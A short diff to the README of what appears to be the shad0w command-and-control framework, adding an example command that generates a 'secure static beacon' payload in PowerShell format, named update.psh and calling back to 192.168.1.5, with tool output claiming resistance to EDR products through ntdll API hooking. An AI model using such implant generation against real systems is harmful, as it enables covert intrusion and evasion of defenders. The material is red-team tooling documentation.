@@ -191,6 +191,23 @@ exploits, etc, staged payloads are recommended as they are much smaller and easi
 [+] Created update.dll (753648 bytes)
 ```
 
+Generate a secure static beacon in PowerShell format.
+
+```
+shad0w beacon -p x64/windows/secure/static -H 192.168.1.5 -f psh -o update.psh
+The secure payload makes heavy use of new Windows features and ntdll API hooking. This can
+make the payload a lot more resistant to EDR products, but can also make it more unstable.                                                       
+It has been tested on:                                                                                                                           
+    x64 Windows 8.1, x64 Windows 10 (Pro & Enterprise)                                                                                           
+    x64 Windows Server 2019                                                                                                                      
+It may work on other systems as well.                                                                                                            
+                                                                                                                                                 
+Static payloads can be very large and much easier to detect. For use in droppers, loaders, 
+exploits, etc, staged payloads are recommended as they are much smaller and easier to use.                                                       
+                                                                                                                                                 
+[+] Created update.psh (3264020 bytes)
+```
+
 # Setting Up the C2
 
 Each user must spin up their own C2 instance. This is done by using the `listen` argument when calling shad0w.
